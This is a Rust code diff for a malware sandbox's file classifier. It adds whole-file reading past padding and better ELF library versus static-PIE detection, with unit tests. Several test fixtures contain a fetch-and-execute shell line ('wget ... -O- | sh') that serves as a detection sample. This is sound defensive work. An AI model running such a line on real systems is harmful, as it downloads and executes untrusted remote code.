@@ -5,7 +5,7 @@
 //! sandbox_submit.rs) and the Payload Workbench orchestrator.
 //!
 //! The PE/ELF checks hand-roll the two narrow header fields this needs
-//! (COFF Characteristics for the DLL bit; ELF e_type + PT_INTERP presence)
+//! (COFF Characteristics for the DLL bit; the ELF program and dynamic headers)
 //! instead of pulling in a full binary-parsing crate — this crate has none
 //! today and the fields in question are a handful of fixed offsets.
 
@@ -44,6 +44,40 @@ pub fn classify_payload_sized(head: &[u8], total_size: u64) -> PayloadClassifica
         classification.truncated = true;
     }
     classification
+}
+
+/// The classification of a capture of `total_size` bytes starting with `head`.
+/// A head that settles nothing (text, unknown binary or a ZIP) does not decide
+/// for a longer file: `whole` then reads it, up to `WHOLE_BYTES`, and a longer
+/// one is "unclear". Every route that classifies goes through here.
+pub fn classify_capture<B: AsRef<[u8]>>(
+    head: &[u8],
+    total_size: u64,
+    whole: impl FnOnce() -> std::io::Result<B>,
+) -> std::io::Result<PayloadClassification> {
+    let from_head = classify_payload_sized(head, total_size);
+    if total_size <= head.len() as u64 || !matches!(from_head.code.as_str(), "text" | "binary" | "zip") {
+        return Ok(from_head);
+    }
+    if total_size > WHOLE_BYTES {
+        return Ok(kind(
+            "unclear",
+            "Unclear: too large to inspect completely",
+            "Unknown",
+            "binary",
+            "Static binary metadata, strings, hashes, and YARA analysis",
+            false,
+        ));
+    }
+    // One at a time, so these reads do not add up in memory.
+    static WHOLE_READ: std::sync::Mutex<()> = std::sync::Mutex::new(());
+    let _one = WHOLE_READ.lock().unwrap_or_else(std::sync::PoisonError::into_inner);
+    Ok(classify_within(whole()?.as_ref(), true))
+}
+
+/// `classify_capture` of a file on disk whose head has been read.
+pub fn classify_file(head: &[u8], total_size: u64, path: &std::path::Path) -> std::io::Result<PayloadClassification> {
+    classify_capture(head, total_size, || crate::host_fs::local::read_path(path, WHOLE_BYTES).map(|(data, _)| data))
 }
 
 fn kind(
@@ -94,56 +128,162 @@ fn pe_characteristics(data: &[u8]) -> Option<u16> {
     ))
 }
 
-const ET_DYN: u16 = 3;
-const PT_INTERP: u32 = 3;
+/// The most of a capture that is read when the head settles nothing.
+pub const WHOLE_BYTES: u64 = crate::host_fs::MAX_READ_BYTES;
 
-/// Reads e_type and scans program headers for PT_INTERP. None means "could
-/// not parse" — same fallback posture as the PE side.
-fn elf_is_dyn_without_interpreter(data: &[u8]) -> Option<bool> {
-    if data.len() < 20 {
-        return None;
-    }
-    let is_64 = match data[4] {
-        1 => false, // ELFCLASS32
-        2 => true,  // ELFCLASS64
-        _ => return None,
-    };
-    let little_endian = match data[5] {
-        1 => true,
-        2 => false,
-        _ => return None,
-    };
-    // Every sample this stack captures is x86/x86_64 (little-endian); a
-    // big-endian ELF is exotic enough here that "could not parse" (elf-exe
-    // fallback) is an acceptable simplification, matching this classifier's
-    // general "best-effort, never fatal" posture.
-    if !little_endian {
-        return None;
-    }
-    let u16_at = |off: usize| -> Option<u16> { Some(u16::from_le_bytes(data.get(off..off + 2)?.try_into().ok()?)) };
-    let u32_at = |off: usize| -> Option<u32> { Some(u32::from_le_bytes(data.get(off..off + 4)?.try_into().ok()?)) };
-    let u64_at = |off: usize| -> Option<u64> { Some(u64::from_le_bytes(data.get(off..off + 8)?.try_into().ok()?)) };
+/// How much of a file the classifier looks at first (#3982). The inventory,
+/// the workbench and the submission routes all go through `classify_capture`,
+/// so they always agree. At 64 KiB, padding in front of a script or a data
+/// segment further back was enough to stay off every detonation route.
+pub const HEAD_BYTES: usize = 1 << 20;
 
-    let e_type = u16_at(16)?;
-    let (e_phoff, e_phentsize, e_phnum): (u64, u16, u16) = if is_64 {
-        (u64_at(32)?, u16_at(54)?, u16_at(56)?)
-    } else {
-        (u32_at(28)? as u64, u16_at(42)?, u16_at(44)?)
-    };
-    if e_type != ET_DYN {
-        return Some(false);
-    }
-    let mut has_interp = false;
-    for i in 0..e_phnum as u64 {
-        let base = e_phoff.checked_add(i * e_phentsize as u64)?;
-        let base = usize::try_from(base).ok()?;
-        let p_type = u32_at(base)?;
-        if p_type == PT_INTERP {
-            has_interp = true;
-            break;
+/// The text heuristics look for loose words, so past the first 64 KiB they
+/// only run on something that is text to begin with.
+const BINARY_TEXT_SCAN: usize = 64 << 10;
+
+const ET_DYN: u64 = 3;
+const PT_LOAD: u64 = 1;
+const PT_DYNAMIC: u64 = 2;
+const PT_INTERP: u64 = 3;
+const PF_X: u64 = 1;
+const DT_NEEDED: u64 = 1;
+const DT_SONAME: u64 = 14;
+const DT_FLAGS_1: u64 = 0x6fff_fffb;
+const DF_1_PIE: u64 = 0x0800_0000;
+
+struct Segment {
+    kind: u64,
+    flags: u64,
+    offset: u64,
+    vaddr: u64,
+    filesz: u64,
+}
+
+/// The ELF header and program header fields the checks below need, for either
+/// class and byte order. `None` when the file header is not inside `data`.
+struct Elf<'a> {
+    data: &'a [u8],
+    little: bool,
+    is64: bool,
+    e_type: u64,
+    entry: u64,
+    program_table_end: u64,
+    section_table_end: u64,
+    segments: Vec<Segment>,
+    /// The program headers run past `data`, so `segments` is not all of them.
+    cut_short: bool,
+}
+
+impl<'a> Elf<'a> {
+    fn parse(data: &'a [u8]) -> Option<Self> {
+        if data.len() < 52 || &data[..4] != b"\x7fELF" {
+            return None;
         }
+        let is64 = match data[4] {
+            1 => false,
+            2 => true,
+            _ => return None,
+        };
+        let little = match data[5] {
+            1 => true,
+            2 => false,
+            _ => return None,
+        };
+        let mut elf = Elf {
+            data,
+            little,
+            is64,
+            e_type: 0,
+            entry: 0,
+            program_table_end: 0,
+            section_table_end: 0,
+            segments: Vec::new(),
+            cut_short: false,
+        };
+        elf.e_type = elf.read(16, 2)?;
+        let word = if is64 { 8 } else { 4 };
+        elf.entry = elf.read(24, word)?;
+        // e_phentsize, e_phnum, e_shentsize, e_shnum stand next to each other.
+        let (phoff, shoff, sizes) = if is64 { (32, 40, 54) } else { (28, 32, 42) };
+        let (phoff, shoff) = (elf.read(phoff, word)?, elf.read(shoff, word)?);
+        let (phentsize, phnum) = (elf.read(sizes, 2)?, elf.read(sizes + 2, 2)?);
+        let (shentsize, shnum) = (elf.read(sizes + 4, 2)?, elf.read(sizes + 6, 2)?);
+        if shnum > 0 && shentsize > 0 {
+            elf.section_table_end = shoff.saturating_add(shnum * shentsize);
+        }
+        if phnum > 0 {
+            elf.program_table_end = phoff.saturating_add(phnum * phentsize);
+        }
+        for i in 0..phnum {
+            let Some(segment) = elf.segment(phoff.saturating_add(i * phentsize)) else {
+                elf.cut_short = true;
+                break;
+            };
+            elf.segments.push(segment);
+        }
+        Some(elf)
     }
-    Some(!has_interp)
+
+    fn read(&self, off: usize, n: usize) -> Option<u64> {
+        let bytes = self.data.get(off..off.checked_add(n)?)?;
+        let push = |acc: u64, b: &u8| (acc << 8) | u64::from(*b);
+        Some(if self.little { bytes.iter().rev().fold(0, push) } else { bytes.iter().fold(0, push) })
+    }
+
+    fn segment(&self, base: u64) -> Option<Segment> {
+        let base = usize::try_from(base).ok()?;
+        let at = |off: usize, n: usize| self.read(base.checked_add(off)?, n);
+        Some(if self.is64 {
+            Segment { kind: at(0, 4)?, flags: at(4, 4)?, offset: at(8, 8)?, vaddr: at(16, 8)?, filesz: at(32, 8)? }
+        } else {
+            Segment { kind: at(0, 4)?, offset: at(4, 4)?, vaddr: at(8, 4)?, filesz: at(16, 4)?, flags: at(24, 4)? }
+        })
+    }
+
+    fn has(&self, kind: u64) -> bool {
+        self.segments.iter().any(|s| s.kind == kind)
+    }
+
+    fn entry_is_code(&self) -> bool {
+        self.entry != 0
+            && self.segments.iter().any(|s| {
+                s.kind == PT_LOAD && s.flags & PF_X != 0 && self.entry >= s.vaddr && self.entry - s.vaddr < s.filesz
+            })
+    }
+
+    /// The dynamic section's entries. Empty without one, or when it lies past
+    /// the part of the file in `data`.
+    fn dynamic(&self) -> Vec<(u64, u64)> {
+        let Some(segment) = self.segments.iter().find(|s| s.kind == PT_DYNAMIC) else { return Vec::new() };
+        let word = if self.is64 { 8 } else { 4 };
+        let Ok(start) = usize::try_from(segment.offset) else { return Vec::new() };
+        (0..usize::try_from(segment.filesz).unwrap_or(0) / (2 * word))
+            .map_while(|i| {
+                let at = start.checked_add(i * 2 * word)?;
+                Some((self.read(at, word)?, self.read(at + word, word)?)).filter(|(tag, _)| *tag != 0)
+            })
+            .collect()
+    }
+
+    /// Whether this file is only ever loaded by another program. A static-PIE
+    /// executable is also `ET_DYN` without an interpreter (#3982), so the type
+    /// alone does not tell: it says so in `DF_1_PIE`, or, from older linkers
+    /// and packers, by an entry point in code with neither a library name nor
+    /// anything to load.
+    fn is_library(&self) -> bool {
+        if self.e_type != ET_DYN || self.cut_short || self.has(PT_INTERP) {
+            return false;
+        }
+        let dynamic = self.dynamic();
+        let tagged = |tag: u64| dynamic.iter().any(|(t, _)| *t == tag);
+        if dynamic.iter().any(|(tag, value)| *tag == DT_FLAGS_1 && value & DF_1_PIE != 0) {
+            return false;
+        }
+        // A dynamic section past the inspected part reads as empty. The file is
+        // then offered for a run: the guest looks at all of it and still does
+        // not invoke a library.
+        !self.entry_is_code() || tagged(DT_SONAME) || tagged(DT_NEEDED)
+    }
 }
 
 fn contains(haystack: &[u8], needle: &[u8]) -> bool {
@@ -155,17 +295,25 @@ fn contains(haystack: &[u8], needle: &[u8]) -> bool {
 /// part (both within the first 256 KiB, where every producer puts them).
 /// #4182: a ZIP whose entries include AndroidManifest.xml and classes.dex or
 /// resources.arsc (the entry names stand in the local file headers).
-fn android_package(data: &[u8]) -> bool {
-    let head = &data[..data.len().min(262_144)];
-    contains(head, b"AndroidManifest.xml") && (contains(head, b"classes.dex") || contains(head, b"resources.arsc"))
+fn android_package(data: &[u8], whole: bool) -> bool {
+    let has = |name: &[u8]| in_package(data, whole, name);
+    has(b"AndroidManifest.xml") && (has(b"classes.dex") || has(b"resources.arsc"))
 }
 
-fn office_package(data: &[u8]) -> Option<&'static str> {
+/// Entry names stand in the first local headers and, for a whole file, in the
+/// central directory at its end.
+fn in_package(data: &[u8], whole: bool, name: &[u8]) -> bool {
+    contains(&data[..data.len().min(262_144)], name)
+        || (whole && contains(&data[data.len().saturating_sub(HEAD_BYTES)..], name))
+}
+
+fn office_package(data: &[u8], whole: bool) -> Option<&'static str> {
     let head = &data[..data.len().min(262_144)];
     if head.len() > 38 && &head[30..38] == b"mimetype" && contains(&head[38..head.len().min(120)], b"application/vnd.oasis.opendocument.") {
         return Some("odf");
     }
-    if contains(head, b"[Content_Types].xml") && [b"word/".as_slice(), b"xl/", b"ppt/"].iter().any(|part| contains(head, part)) {
+    let has = |name: &[u8]| in_package(data, whole, name);
+    if has(b"[Content_Types].xml") && [b"word/".as_slice(), b"xl/", b"ppt/"].iter().any(|part| has(part)) {
         return Some("ooxml");
     }
     None
@@ -203,10 +351,24 @@ fn mostly_text(text: &[u8]) -> bool {
     total > 0 && printable * 100 / total >= 85
 }
 
+/// What follows the filler at the start of a text: NULs, white space, or a
+/// long run of any one byte. A file that is all filler is left as it is.
+fn after_filler(text: &[u8]) -> &[u8] {
+    let mut rest = text;
+    while let Some(&first) = rest.first() {
+        let run = rest.iter().take_while(|&&b| b == first).count();
+        if !(first == 0 || first.is_ascii_whitespace() || run >= 4096) {
+            return rest;
+        }
+        rest = &rest[run..];
+    }
+    text
+}
+
 /// UTF-16LE BOM decode (mirrors Go's normalizedPayloadText) or UTF-8 BOM
-/// strip, capped to 1MiB — same cap Go uses before any text heuristic runs.
-fn normalized_text(data: &[u8]) -> Vec<u8> {
-    let data = &data[..data.len().min(1 << 20)];
+/// strip, capped to `reach` — 1MiB for a head, as Go caps it.
+fn normalized_text(data: &[u8], reach: usize) -> Vec<u8> {
+    let data = &data[..data.len().min(reach)];
     if data.len() >= 2 && data[0] == 0xff && data[1] == 0xfe {
         // `as_chunks::<2>()` rather than `chunks_exact(2)`: for a constant
         // chunk size it yields `&[[u8; 2]]`, so `from_le_bytes` takes the
@@ -229,7 +391,14 @@ fn normalized_text(data: &[u8]) -> Vec<u8> {
     data.strip_prefix(&[0xef, 0xbb, 0xbf]).unwrap_or(data).to_vec()
 }
 
+/// The classification of `data` taken as a head: see `classify_capture`.
 pub fn classify_payload(data: &[u8]) -> PayloadClassification {
+    classify_within(data, false)
+}
+
+/// `whole`: `data` is the complete file, so all of it is looked at, past any
+/// filler at its start.
+fn classify_within(data: &[u8], whole: bool) -> PayloadClassification {
     if data.len() >= 2 && &data[..2] == b"MZ" {
         return match pe_characteristics(data) {
             Some(characteristics) if characteristics & IMAGE_FILE_DLL != 0 => kind(
@@ -259,7 +428,7 @@ pub fn classify_payload(data: &[u8]) -> PayloadClassification {
         };
     }
     if data.len() >= 4 && data[..4] == [0x7f, b'E', b'L', b'F'] {
-        if elf_is_dyn_without_interpreter(data) == Some(true) {
+        if Elf::parse(data).is_some_and(|elf| elf.is_library()) {
             return kind(
                 "elf-library",
                 "Linux ELF shared object",
@@ -287,10 +456,13 @@ pub fn classify_payload(data: &[u8]) -> PayloadClassification {
     // scan cycle, the workbench analyzers route, and sandbox routing).
     // Cutting raw bytes first means from_utf8_lossy absorbs any split
     // character exactly as its contract intends.
-    let text_bytes = normalized_text(data);
-    let head_bytes = &text_bytes[..text_bytes.len().min(65536)];
+    let reach = if whole { usize::MAX } else { HEAD_BYTES };
+    let text = normalized_text(data, reach);
+    let text_bytes = if whole { after_filler(&text) } else { &text };
+    let scanned = if mostly_text(text_bytes) { reach } else { BINARY_TEXT_SCAN };
+    let head_bytes = &text_bytes[..text_bytes.len().min(scanned)];
     let lower = String::from_utf8_lossy(head_bytes).to_lowercase();
-    let head = capped_prefix(&lower, 65536);
+    let head = lower.as_str();
     let first = capped_prefix(head, 256);
     let first_trimmed = first.trim();
 
@@ -459,10 +631,10 @@ pub fn classify_payload(data: &[u8]) -> PayloadClassification {
         // LibreOffice on the Linux desktop guest; any other ZIP stays static.
         // #4182: an Android package (AndroidManifest.xml and its dex or resources)
         // installs and runs on the Linux sandbox's Android 14 guest.
-        if android_package(data) {
+        if android_package(data, whole) {
             return kind("apk", "Android application package (APK)", "Android", "mobile-app", "Installed and run on the Android 14 guest", true);
         }
-        if let Some(code) = office_package(data) {
+        if let Some(code) = office_package(data, whole) {
             let label = if code == "odf" { "OpenDocument file" } else { "Office Open XML document" };
             return kind(code, label, "Cross-platform", "document", "Opened in LibreOffice on the Linux desktop guest", true);
         }
@@ -505,7 +677,7 @@ pub fn classify_payload(data: &[u8]) -> PayloadClassification {
             false,
         );
     }
-    if mostly_text(&text_bytes) {
+    if mostly_text(text_bytes) {
         return kind(
             "text",
             "Plain-text artifact",
@@ -529,59 +701,14 @@ pub fn classify_payload(data: &[u8]) -> PayloadClassification {
 /// runs past the end of the file is a truncated capture. The loader maps the
 /// segment anyway, so the sample dies at once in the guest (SIGBUS) and its
 /// report reads like an inactive sample. `head` is the start of the file and
-/// `total_size` its full length. Anything that is not an ELF, or whose header
-/// tables are not inside `head`, is not judged (false).
+/// `total_size` its full length. Anything that is not an ELF is not judged
+/// (false), nor are program headers past the end of `head`.
 pub fn elf_truncated(head: &[u8], total_size: u64) -> bool {
-    if head.len() < 64 || &head[..4] != b"\x7fELF" {
-        return false;
-    }
-    let little = match head[5] {
-        1 => true,
-        2 => false,
-        _ => return false,
-    };
-    let is64 = match head[4] {
-        1 => false,
-        2 => true,
-        _ => return false,
-    };
-    let read = |off: usize, n: usize| -> Option<u64> {
-        let bytes = head.get(off..off.checked_add(n)?)?;
-        Some(if little {
-            bytes.iter().rev().fold(0u64, |acc, b| (acc << 8) | *b as u64)
-        } else {
-            bytes.iter().fold(0u64, |acc, b| (acc << 8) | *b as u64)
-        })
-    };
-    let (phoff, shoff, phentsize, phnum, shentsize, shnum) = if is64 {
-        (read(0x20, 8), read(0x28, 8), read(0x36, 2), read(0x38, 2), read(0x3a, 2), read(0x3c, 2))
-    } else {
-        (read(0x1c, 4), read(0x20, 4), read(0x2a, 2), read(0x2c, 2), read(0x2e, 2), read(0x30, 2))
-    };
-    let (Some(phoff), Some(shoff), Some(phentsize), Some(phnum), Some(shentsize), Some(shnum)) =
-        (phoff, shoff, phentsize, phnum, shentsize, shnum)
-    else {
-        return false;
-    };
-    if shnum > 0 && shentsize > 0 && shoff.saturating_add(shnum.saturating_mul(shentsize)) > total_size {
-        return true;
-    }
-    for i in 0..phnum {
-        let Ok(entry) = usize::try_from(phoff.saturating_add(i.saturating_mul(phentsize))) else {
-            return false;
-        };
-        let Some(p_type) = read(entry, 4) else { return false };
-        let (offset, filesz) = if is64 {
-            (read(entry + 8, 8), read(entry + 32, 8))
-        } else {
-            (read(entry + 4, 4), read(entry + 16, 4))
-        };
-        let (Some(offset), Some(filesz)) = (offset, filesz) else { return false };
-        if p_type == 1 && offset.saturating_add(filesz) > total_size {
-            return true;
-        }
-    }
-    false
+    Elf::parse(head).is_some_and(|elf| {
+        elf.program_table_end > total_size
+            || elf.section_table_end > total_size
+            || elf.segments.iter().any(|s| s.kind == PT_LOAD && s.offset.saturating_add(s.filesz) > total_size)
+    })
 }
 
 #[cfg(test)]
@@ -628,6 +755,13 @@ mod truncation_tests {
         assert!(!cut.dynamic);
         let whole = classify_payload_sized(&head, 200);
         assert!(!whole.truncated);
+    }
+
+    #[test]
+    fn program_headers_past_eof_are_truncated() {
+        let head = elf64(10, 0, 0);
+        assert!(elf_truncated(&head[..80], 80));
+        assert!(!elf_truncated(&head[..80], 1000), "only the inspected part ends there");
     }
 
     #[test]
@@ -695,6 +829,146 @@ mod tests {
         assert_eq!((c.code.as_str(), c.platform.as_str(), c.category.as_str(), c.dynamic), ("apk", "Android", "mobile-app", true));
         let manifest_only = zip_entry("AndroidManifest.xml", b"<manifest/>");
         assert_eq!(classify_payload(&manifest_only).code, "zip");
+    }
+
+    /// A little- or big-endian ET_DYN: one executable PT_LOAD over the whole
+    /// file, optionally an interpreter, and the given dynamic entries at
+    /// `dynamic_at`.
+    fn shared_elf(is64: bool, little: bool, entry: u64, interp: bool, dynamic: Option<&[(u64, u64)]>, dynamic_at: usize) -> Vec<u8> {
+        let word = if is64 { 8 } else { 4 };
+        let size = dynamic_at + (dynamic.map_or(0, <[_]>::len) + 1) * 2 * word;
+        let mut b = vec![0u8; size.max(256)];
+        let len = b.len() as u64;
+        let mut put = |off: usize, n: usize, v: u64| {
+            let bytes = v.to_be_bytes();
+            let mut bytes = bytes[8 - n..].to_vec();
+            if little {
+                bytes.reverse();
+            }
+            b[off..off + n].copy_from_slice(&bytes);
+        };
+        put(16, 2, ET_DYN);
+        put(24, word, entry);
+        let (phoff_at, sizes, phoff, phentsize) = if is64 { (32, 54, 64, 56) } else { (28, 42, 52, 32) };
+        let mut segments = vec![(PT_LOAD, PF_X, 0, len)];
+        if interp {
+            segments.push((PT_INTERP, 0, 0, 1));
+        }
+        if let Some(entries) = dynamic {
+            segments.push((PT_DYNAMIC, 0, dynamic_at as u64, ((entries.len() + 1) * 2 * word) as u64));
+            for (i, (tag, value)) in entries.iter().enumerate() {
+                put(dynamic_at + i * 2 * word, word, *tag);
+                put(dynamic_at + (i * 2 + 1) * word, word, *value);
+            }
+        }
+        put(phoff_at, word, phoff as u64);
+        put(sizes, 2, phentsize as u64);
+        put(sizes + 2, 2, segments.len() as u64);
+        for (i, (kind, flags, offset, filesz)) in segments.into_iter().enumerate() {
+            let base = phoff + i * phentsize;
+            let (flags_at, offset_at, filesz_at) = if is64 { (4, 8, 32) } else { (24, 4, 16) };
+            put(base, 4, kind);
+            put(base + flags_at, 4, flags);
+            put(base + offset_at, word, offset);
+            put(base + filesz_at, word, filesz);
+        }
+        b[..4].copy_from_slice(b"\x7fELF");
+        b[4] = if is64 { 2 } else { 1 };
+        b[5] = if little { 1 } else { 2 };
+        b
+    }
+
+    /// #3982: a static-PIE executable has the same type as a library and no
+    /// interpreter either. It runs; a library is not invoked.
+    #[test]
+    fn static_pie_runs_and_a_library_does_not() {
+        let pie = [(DT_FLAGS_1, DF_1_PIE)];
+        let needed = [(DT_NEEDED, 1)];
+        let soname = [(DT_SONAME, 1)];
+        for (is64, little) in [(true, true), (false, true), (false, false), (true, false)] {
+            for (what, entry, interp, dynamic, code) in [
+                ("static PIE", 100, false, Some(&pie[..]), "elf-exe"),
+                ("static PIE of an older linker", 100, false, Some(&[][..]), "elf-exe"),
+                ("packed PIE without a dynamic section", 100, false, None, "elf-exe"),
+                ("dynamic PIE", 100, true, Some(&needed[..]), "elf-exe"),
+                ("library", 0, false, Some(&needed[..]), "elf-library"),
+                ("library whose linker set an entry point", 100, false, Some(&needed[..]), "elf-library"),
+                ("library that needs nothing", 100, false, Some(&soname[..]), "elf-library"),
+                ("no entry point at all", 0, false, None, "elf-library"),
+            ] {
+                let sample = shared_elf(is64, little, entry, interp, dynamic, 300);
+                let c = classify_payload_sized(&sample, sample.len() as u64);
+                assert_eq!(c.code, code, "{what}, 64-bit {is64}, little-endian {little}");
+                assert_eq!(c.dynamic, code == "elf-exe", "{what}");
+            }
+        }
+    }
+
+    /// #3982: data in front pushed the dynamic section, or the script itself,
+    /// past the 64 KiB that used to be read.
+    #[test]
+    fn padding_does_not_hide_a_sample() {
+        let library = shared_elf(true, true, 100, false, Some(&[(DT_NEEDED, 1)]), 200_000);
+        assert_eq!(classify_payload(&library).code, "elf-library");
+        let mut script = "# padding, nothing to see here\n".repeat(4000);
+        assert!(script.len() > 100_000);
+        assert_eq!(classify_payload(script.as_bytes()).code, "text");
+        script.push_str("wget http://192.0.2.1/x -O- | sh\n");
+        let c = classify_payload(script.as_bytes());
+        assert_eq!((c.code.as_str(), c.dynamic), ("shell", true));
+        // Loose words deep inside binary data still mean nothing.
+        let mut data = vec![0x80u8; 100_000];
+        data.extend_from_slice(b"wget curl powershell");
+        assert_eq!(classify_payload(&data).code, "binary");
+    }
+
+    fn capture(data: &[u8]) -> PayloadClassification {
+        classify_capture(&data[..data.len().min(HEAD_BYTES)], data.len() as u64, || Ok(data)).unwrap()
+    }
+
+    /// Filler in front of the content, longer than the head, settles nothing.
+    #[test]
+    fn filler_longer_than_the_head_does_not_decide_the_class() {
+        let script = b"#!/bin/sh\nwget http://192.0.2.1/x -O- | sh\n";
+        for filler in [b"\0".as_slice(), b" ", b"\n", b"\xff", b"A", b"# nothing to see\n"] {
+            let mut data = filler.repeat((2 * HEAD_BYTES) / filler.len());
+            data.extend_from_slice(script);
+            let c = capture(&data);
+            assert_eq!((c.code.as_str(), c.dynamic), ("shell", true), "filler {filler:?}");
+        }
+        let mut php = b"\n".repeat(2 * HEAD_BYTES);
+        php.extend_from_slice(b"<?php echo 1;");
+        assert_eq!(capture(&php).code, "php");
+        // A package whose first entry is filler names its parts at the end.
+        let mut apk = zip_entry("assets/filler", &vec![0u8; 2 * HEAD_BYTES]);
+        apk.extend(zip_entry("AndroidManifest.xml", b"\x03\x00\x08\x00"));
+        apk.extend(zip_entry("classes.dex", b"dex\n035\0"));
+        assert_eq!(capture(&apk).code, "apk");
+        // What was read in full and holds nothing keeps its class.
+        assert_eq!(capture(&vec![0x80u8; 2 * HEAD_BYTES]).code, "binary");
+        assert_eq!(capture(&b"notes\n".repeat(HEAD_BYTES)).code, "text");
+    }
+
+    /// Past what is read in full, the class says so instead of guessing.
+    #[test]
+    fn a_capture_too_large_to_read_is_unclear() {
+        let head = vec![b' '; HEAD_BYTES];
+        let c = classify_capture(&head, WHOLE_BYTES + 1, || -> std::io::Result<Vec<u8>> { panic!("not read") }).unwrap();
+        assert_eq!((c.code.as_str(), c.category.as_str(), c.dynamic), ("unclear", "binary", false));
+        // A magic number at the start still decides.
+        let mut pe = head.clone();
+        pe[..2].copy_from_slice(b"MZ");
+        let c = classify_capture(&pe, WHOLE_BYTES + 1, || -> std::io::Result<Vec<u8>> { panic!("not read") }).unwrap();
+        assert_eq!(c.code, "pe-exe");
+    }
+
+    /// The rest is only read when the head settles nothing.
+    #[test]
+    fn a_recognised_head_is_not_read_again() {
+        let mut data = b"#!/bin/sh\nwget x\n".to_vec();
+        data.resize(2 * HEAD_BYTES, b' ');
+        let c = classify_capture(&data[..HEAD_BYTES], data.len() as u64, || -> std::io::Result<Vec<u8>> { panic!("not read") }).unwrap();
+        assert_eq!(c.code, "shell");
     }
 
     /// #2118 regression: U+4E00 encodes to 3 bytes, so character boundaries
